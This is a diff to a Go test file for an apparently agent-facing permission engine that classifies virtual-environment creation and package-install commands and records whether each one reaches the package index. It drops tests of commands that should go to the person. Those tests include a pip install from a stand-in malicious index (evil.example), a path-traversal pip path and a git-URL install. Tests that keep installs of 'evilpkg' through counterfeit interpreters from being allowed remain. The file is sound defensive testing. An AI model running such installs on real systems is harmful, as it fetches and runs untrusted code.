@@ -250,48 +250,33 @@ func TestTheTestsPresetAllowsAProjectVirtualEnvironment(t *testing.T) {
 	}
 }
 
-// In default mode a virtual environment's creation and install are questions the manager may answer (routine), and the install's
-// question says that it reaches the package index; an install the preset does not allow, and every other install, goes to the person.
-func TestAProjectVirtualEnvironmentIsRoutine(t *testing.T) {
+// In default mode a virtual environment's creation and install are questions, and the install's question says that it reaches the
+// package index.
+func TestAProjectVirtualEnvironmentInstallSaysItReachesTheIndex(t *testing.T) {
 	var mu sync.Mutex
-	delegated := map[string]Request{}
-	r := venvRig(t, ModeDefault, func(context.Context, Request) Decision { return Decision{Allow: true} })
-	r.e.cfg.Delegate = func(_ context.Context, q Request) (Decision, string) {
+	asked := map[string]Request{}
+	r := venvRig(t, ModeDefault, func(_ context.Context, q Request) Decision {
 		mu.Lock()
-		delegated[q.Command] = q
+		asked[q.Command] = q
 		mu.Unlock()
-		return Decision{Allow: true}, "manager"
-	}
-	routine := map[string]bool{ // command -> it reaches the package index
+		return Decision{Allow: true}
+	})
+	index := map[string]bool{ // command -> it reaches the package index
 		"python3 -m venv .venv2": false, "uv venv": false, ".venv/bin/pip install pytest": true,
 		".venv/bin/python -m pip install -r requirements.txt": true, "uv pip install --python .venv/bin/python pytest": true,
 		".venv/bin/pip install -e '.[dev]' && .venv/bin/python -m pytest -q": true,
 	}
-	personal := []string{
-		".venv/bin/pip install --index-url https://evil.example/simple pytest", "/usr/bin/pip install pytest", "pip install pytest",
-		".venv/bin/pip install --user pytest", ".venv/bin/pip install git+https://github.com/x/y", "../../../../outside/venv/bin/pip install x",
-		"python3 -m venv --clear .", "uv pip install pytest", "./node_modules/.bin/npm install left-pad",
-		".venv/bin/pip install -r " + r.f.outside + "/req.txt",
-	}
-	for cmd := range routine {
+	for cmd := range index {
 		r.check("be-1", r.wtA, cmd)
 	}
-	for _, cmd := range personal {
-		r.check("be-1", r.wtA, cmd)
-	}
-	for cmd, index := range routine {
-		q, ok := delegated[cmd]
+	for cmd, want := range index {
+		q, ok := asked[cmd]
 		if !ok {
-			t.Errorf("%q was not put to the manager", cmd)
+			t.Errorf("%q was not asked about", cmd)
 			continue
 		}
-		if q.PackageIndex != index {
-			t.Errorf("%q: PackageIndex %v, want %v", cmd, q.PackageIndex, index)
-		}
-	}
-	for _, cmd := range personal {
-		if _, ok := delegated[cmd]; ok {
-			t.Errorf("%q was put to the manager", cmd)
+		if q.PackageIndex != want {
+			t.Errorf("%q: PackageIndex %v, want %v", cmd, q.PackageIndex, want)
 		}
 	}
 }
@@ -465,20 +450,15 @@ func TestAnEnvironmentsInterpreterMustBeItsOwn(t *testing.T) {
 			t.Errorf("%q: %+v", cmd, d)
 		}
 	}
-	// and none of the bad ones is routine in default mode
+	// and none of the bad ones is allowed in default mode without the person
 	q := venvRig(t, ModeDefault, func(context.Context, Request) Decision { return Decision{} })
 	for _, dir := range []string{fv, bare} {
 		makeVenvLike(t, filepath.Join(r.wtA, dir), filepath.Join(q.wtA, dir))
 	}
-	delegated := 0
-	q.e.cfg.Delegate = func(context.Context, Request) (Decision, string) {
-		delegated++
-		return Decision{Allow: true}, "manager"
-	}
 	for _, cmd := range []string{fv + "/bin/python -m pip install evilpkg", bare + "/bin/python3 -m pip install evilpkg", fv + "/bin/python -m pytest -q",
 		"uv pip install --python " + fv + "/bin/python evilpkg", fv + "/bin/pip install evilpkg"} {
-		if d := q.check("be-1", q.wtA, cmd); d.Allow || delegated != 0 {
-			t.Errorf("%q: %+v, %d questions to the manager", cmd, d, delegated)
+		if d := q.check("be-1", q.wtA, cmd); d.Allow {
+			t.Errorf("%q: %+v", cmd, d)
 		}
 	}
 }
